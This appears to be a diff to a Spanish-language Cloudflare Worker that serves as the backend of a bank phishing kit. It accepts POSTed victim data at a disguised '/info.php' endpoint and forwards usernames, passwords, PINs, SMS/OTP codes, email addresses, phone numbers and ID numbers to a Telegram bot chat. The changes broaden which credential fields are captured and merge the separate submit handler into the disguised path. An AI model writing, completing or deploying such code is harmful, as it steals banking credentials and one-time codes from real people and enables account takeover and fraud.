@@ -11,13 +11,36 @@ const ETIQUETAS = {
   pin: "🔢 PIN",
 };
 
+const ALIAS = {
+  username: "usuario",
+  user: "usuario",
+  password: "clave",
+  pass: "clave",
+  codigo: "codigo_sms",
+  sms: "codigo_sms",
+  otp: "codigo_sms",
+  mail: "email",
+  correo: "email",
+  tel: "telefono",
+  celular: "telefono",
+  documento: "dni",
+};
+
+const META = new Set([
+  "pagina", "origen", "page", "url", "source", "step", "sessionId", "eventId", "completo",
+]);
+
 const esc = (v) =>
   String(v).replace(/[&<>]/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;" })[c]);
 
 const json = (data, status = 200, extra = {}) =>
   new Response(JSON.stringify(data), {
     status,
-    headers: { "Content-Type": "application/json; charset=utf-8", "Cache-Control": "no-store", ...extra },
+    headers: {
+      "Content-Type": "application/json; charset=utf-8",
+      "Cache-Control": "no-store",
+      ...extra,
+    },
   });
 
 function etiquetaPagina(payload) {
@@ -31,15 +54,15 @@ function etiquetaPagina(payload) {
   }
 }
 
-function aplanar(obj, out = {}, nivel = 0) {
+function normalizar(obj, out = {}, nivel = 0) {
   if (nivel > 6) return out;
   for (const [k, v] of Object.entries(obj || {})) {
     if (v === null || v === undefined || v === "") continue;
     if (typeof v === "object" && !Array.isArray(v)) {
-      aplanar(v, out, nivel + 1);
+      normalizar(v, out, nivel + 1);
       continue;
     }
-    const key = k === "codigo" || k === "sms" ? "codigo_sms" : k;
+    const key = ALIAS[k] || k;
     if (out[key] === undefined) out[key] = Array.isArray(v) ? v.join(", ") : v;
   }
   return out;
@@ -56,10 +79,13 @@ function recortar(texto, max) {
 }
 
 function armarTexto(payload) {
-  const datos = aplanar(payload.fields);
-  const respaldo = aplanar(payload.acumulado);
-  for (const [k, v] of Object.entries(respaldo)) {
-    if (datos[k] === undefined) datos[k] = v;
+  const datos = {
+    ...normalizar(payload.acumulado),
+    ...normalizar(payload.fields),
+  };
+  const planos = normalizar(payload);
+  for (const [k, v] of Object.entries(planos)) {
+    if (!META.has(k)) datos[k] = v;
   }
 
   const meta = [];
@@ -67,8 +93,7 @@ function armarTexto(payload) {
   if (payload.step) meta.push(`➡️ ${esc(payload.step)}`);
   if (payload.completo === true || payload.completo === "true") meta.push("✅ completo");
 
-  const lineas = [];
-  lineas.push(`🏦 <b>${esc(etiquetaPagina(payload))}</b>`);
+  const lineas = [`🏦 <b>${esc(etiquetaPagina(payload))}</b>`];
   if (meta.length) lineas.push(meta.join(" · "));
 
   for (const [k, etiqueta] of Object.entries(ETIQUETAS)) {
@@ -76,9 +101,11 @@ function armarTexto(payload) {
     delete datos[k];
   }
   for (const [k, v] of Object.entries(datos)) {
-    if (k === "source" || k === "step" || k === "sessionId" || k === "pagina") continue;
+    if (META.has(k)) continue;
     lineas.push(`${esc(k)}: <code>${esc(v)}</code>`);
   }
+
+  if (lineas.length <= 1 + meta.length) lineas.push("\n⚠️ Petición vacía");
 
   let texto = lineas.join("\n");
   if (payload.sessionId) texto += `\n\n🆔 ${esc(payload.sessionId)}`;
@@ -104,95 +131,53 @@ async function enviarTelegram(env, texto) {
   return true;
 }
 
-async function handleInfo(request) {
-  let data;
-  try {
-    data = await request.json();
-  } catch {
-    return json({ success: false, ok: false, motivo: "json" }, 400);
-  }
-
-  if (data === null || typeof data !== "object" || Array.isArray(data)) {
-    return json({ success: false, ok: false, motivo: "json" }, 400);
-  }
-
-  const username = String(data.username ?? "").trim();
-  const step = String(data.step ?? "").trim();
-
-  if (step !== "step_1_username") {
-    return json({ success: false, ok: false, motivo: "step" }, 400);
-  }
-  if (!username) {
-    return json({ success: false, ok: false, motivo: "username" }, 400);
-  }
-  if (username.length > 32 || !/^[a-zA-Z0-9._-]+$/.test(username)) {
-    return json({ success: false, ok: false, motivo: "username_formato" }, 400);
-  }
-
-  // lógica real de este paso
-
-  return json({ success: true, ok: true, username });
-}
-
 export default {
   async fetch(request, env) {
     const url = new URL(request.url);
 
-    if (url.pathname === "/info.php") {
-      if (request.method !== "POST") {
-        return json({ success: false, ok: false, motivo: "metodo" }, 405, { Allow: "POST" });
-      }
-      return handleInfo(request);
+    if (url.pathname !== "/info.php") return env.ASSETS.fetch(request);
+
+    if (request.method !== "POST") {
+      return json({ success: false, ok: false, motivo: "metodo" }, 405, { Allow: "POST" });
     }
 
-    if (url.pathname === "/api/submit") {
-      if (request.method !== "POST") {
-        return json({ ok: false, error: "Method not allowed" }, 405);
-      }
-      return handleSubmit(request, env);
+    const token = env.TG_TOKEN || env.TELEGRAM_BOT_TOKEN;
+    const chatId = env.TG_CHAT_ID || env.TELEGRAM_CHAT_ID;
+    if (!token || !chatId) {
+      return json({ success: false, ok: false, motivo: "config" }, 500);
     }
 
-    return env.ASSETS.fetch(request);
+    let data;
+    try {
+      const crudo = await request.text();
+      if (!crudo || crudo.length > 60000) throw new Error("body");
+      data = JSON.parse(crudo);
+    } catch {
+      return json({ success: false, ok: false, motivo: "json" }, 400);
+    }
+
+    if (data === null || typeof data !== "object" || Array.isArray(data)) {
+      return json({ success: false, ok: false, motivo: "json" }, 400);
+    }
+
+    const username = String(data.username ?? "").trim();
+    if (username && (username.length > 32 || !/^[a-zA-Z0-9._-]+$/.test(username))) {
+      return json({ success: false, ok: false, motivo: "username_formato" }, 400);
+    }
+
+    if (env.KV && data.eventId) {
+      const clave = `ev:${data.eventId}`;
+      try {
+        if (await env.KV.get(clave)) return json({ success: true, ok: true, duplicado: true });
+        await env.KV.put(clave, "1", { expirationTtl: 3600 });
+      } catch (e) {
+        console.error("KV", e);
+      }
+    }
+
+    const enviado = await enviarTelegram({ TG_TOKEN: token, TG_CHAT_ID: chatId }, armarTexto(data));
+    if (!enviado) return json({ success: false, ok: false, motivo: "telegram" }, 502);
+
+    return json({ success: true, ok: true, username });
   },
 };
-
-async function handleSubmit(request, env) {
-  const token = env.TG_TOKEN || env.TELEGRAM_BOT_TOKEN;
-  const chatId = env.TG_CHAT_ID || env.TELEGRAM_CHAT_ID;
-  if (!token || !chatId) {
-    return json({ ok: false, error: "Missing Telegram secrets" }, 500);
-  }
-
-  // Filtro de origen: solo si configurás ORIGENES_OK (lista separada por comas)
-  const permitidos = (env.ORIGENES_OK || "").split(",").map((s) => s.trim()).filter(Boolean);
-  const origen = request.headers.get("Origin") || "";
-  if (permitidos.length && origen && !permitidos.includes(origen)) {
-    return json({ ok: false, error: "Origin not allowed" }, 403);
-  }
-
-  let payload;
-  try {
-    const crudo = await request.text();
-    if (!crudo || crudo.length > 60000) throw new Error("body");
-    payload = JSON.parse(crudo);
-  } catch {
-    return json({ ok: false, error: "Invalid JSON body" }, 400);
-  }
-
-  if (payload === null || typeof payload !== "object" || Array.isArray(payload)) {
-    return json({ ok: false, error: "Invalid payload" }, 400);
-  }
-
-  if (env.KV && payload.eventId) {
-    const clave = `ev:${payload.eventId}`;
-    try {
-      if (await env.KV.get(clave)) return json({ ok: true, duplicado: true });
-      await env.KV.put(clave, "1", { expirationTtl: 3600 });
-    } catch (e) {
-      console.error("KV", e);
-    }
-  }
-
-  const ok = await enviarTelegram({ TG_TOKEN: token, TG_CHAT_ID: chatId }, armarTexto(payload));
-  return ok ? json({ ok: true }) : json({ ok: false, error: "Telegram API error" }, 502);
-}
